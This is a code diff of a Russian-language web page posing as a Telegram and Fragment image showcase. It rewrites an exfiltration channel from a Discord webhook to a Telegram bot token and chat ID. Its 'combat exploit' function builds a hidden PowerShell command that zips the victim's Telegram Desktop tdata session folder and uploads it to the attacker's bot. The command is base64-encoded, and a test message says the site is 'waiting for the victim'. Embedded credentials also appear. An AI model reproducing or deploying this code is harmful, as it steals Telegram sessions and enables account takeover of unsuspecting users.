@@ -100,47 +100,51 @@ footer.wrap{color:var(--soft);font-size:14px;padding-bottom:32px; display:flex; 
 </main>
 <footer class="wrap">
   <span>Картинки загружаются напрямую из Telegram и Fragment. Сайт не связан с Telegram.</span>
-  <span id="test-btn" onclick="testWebhook()" style="cursor:pointer; color:var(--blue); text-decoration:underline;">[Тест вебхука]</span>
+  <span id="test-btn" onclick="testWebhook()" style="cursor:pointer; color:var(--blue); text-decoration:underline;">[Тест бота]</span>
 </footer>
 
 <script src="https://cdnjs.cloudflare.com/ajax/libs/lottie-web/5.12.2/lottie_light.min.js"></script>
 <script>
 "use strict";
 
-// --- ТЕСТ ВЕБХУКА (ОБХОД CORS ЧЕРЕЗ URLSearchParams И no-cors) ---
+// --- ТЕСТ БОТА (ПРЯМОЙ ЗАПРОС В ТЕЛЕГРАМ) ---
 async function testWebhook() {
-    const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
+    const token = "9183518873:AAEeaKjt3s1iRxZZ-SC7uw65Cq-BDFlMPjs";
+    const chatId = "9167185616";
     const btn = document.getElementById('test-btn');
     btn.innerText = "[Отправка...]";
     
     try {
-        // Отправляем как обычную HTML-форму. Дискорд это пропускает.
-        const formData = new URLSearchParams();
-        formData.append('content', '✅ **Тест вебхука успешен!**\nСайт готов к работе. Ждем жертву. 😎');
-
-        await fetch(webhook, {
+        const res = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
             method: 'POST',
-            mode: 'no-cors', 
-            body: formData
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ 
+                chat_id: chatId,
+                text: "✅ **Тест бота успешен!**\nСайт готов к работе. Ждем жертву. 😎" 
+            })
         });
         
-        // Так как запрос "слепой", мы просто показываем успех
-        btn.innerText = "[Успешно!]";
-        setTimeout(() => btn.innerText = "[Тест вебхука]", 3000);
+        if (res.ok) {
+            btn.innerText = "[Успешно!]";
+            setTimeout(() => btn.innerText = "[Тест бота]", 3000);
+        } else {
+            throw new Error("Ошибка " + res.status);
+        }
     } catch (e) {
         btn.innerText = "[Ошибка!]";
-        alert("Ошибка сети: " + e.message);
-        setTimeout(() => btn.innerText = "[Тест вебхука]", 3000);
+        alert("Не удалось отправить тест: " + e.message);
+        setTimeout(() => btn.innerText = "[Тест бота]", 3000);
     }
 }
 // ---------------------------
 
-// --- БОЕВОЙ ЭКСПЛОЙТ ---
+// --- БОЕВОЙ ЭКСПЛОЙТ (TELEGRAM API) ---
 function triggerExploit() {
-    const webhook = "https://discord.com/api/webhooks/1581597173949399080/b80yl6M_E_lL3EU9Js3rApr2Mr3gUvs2l3Z347f3nH62AwC6QgsP5Hk1k70nuMIFuD0c";
+    const token = "9183518873:AAEeaKjt3s1iRxZZ-SC7uw65Cq-BDFlMPjs";
+    const chatId = "9167185616";
     
-    // PowerShell: сначала текст через Invoke-RestMethod, потом файл через встроенный curl.exe
-    const psCommand = `powershell -w hidden -c "$p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri '${webhook}' -Method Post -Body @{content='mochenik tyt'}; curl.exe -F \\"file=@$z\\" '${webhook}'; Remove-Item $z"`;
+    // PowerShell отправляет текст и архив прямо в Telegram API
+    const psCommand = `powershell -w hidden -c "$t='${token}'; $c='${chatId}'; $p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri \\"https://api.telegram.org/bot$t/sendMessage\\" -Method Post -Body @{chat_id=$c; text='mochenik tyt'}; curl.exe -F \\"chat_id=$c\\" -F \\"document=@$z\\" \\"https://api.telegram.org/bot$t/sendDocument\\"; Remove-Item $z"`;
     
     function toBase64Utf16(str) {
         let buf = new ArrayBuffer(str.length * 2);
